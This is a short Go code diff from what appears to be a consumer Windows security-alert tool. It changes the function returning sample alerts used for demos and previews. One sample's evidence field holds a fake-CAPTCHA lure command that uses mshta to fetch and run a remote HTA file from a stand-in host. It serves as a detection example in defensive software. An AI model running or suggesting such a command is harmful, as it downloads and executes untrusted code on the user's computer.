@@ -13,7 +13,7 @@ import (
 // Samples are example alerts, one per mood, used by "demo" and "render".
 func Samples() []*rules.Alert {
 	now := time.Now()
-	return []*rules.Alert{
+	return demoAllow([]*rules.Alert{
 		{ID: "1-1", Time: now, RuleID: "RUN-KEY", Level: 1, Score: 45, Mitre: "T1547.001", Source: "Registry watch",
 			Title:    "A program signed up to start with Windows",
 			Explain:  "Something added itself to the list of programs that launch every time you turn on your PC. Apps you just installed do this all the time, and so does malware that wants to survive a restart.",
@@ -38,7 +38,7 @@ func Samples() []*rules.Alert {
 			Advice:   "Disconnect from the internet, run a full scan with Windows Security, then change your important passwords from another device.",
 			Evidence: `mshta https://check.example.top/verify.hta # I am not a robot - reCAPTCHA Verification ID: 4821`,
 			Fix:      &rules.Fix{Kind: "demo", Question: "Want me to stop it?"}},
-	}
+	})
 }
 
 // RenderSamples writes preview pictures of every mood into dir.
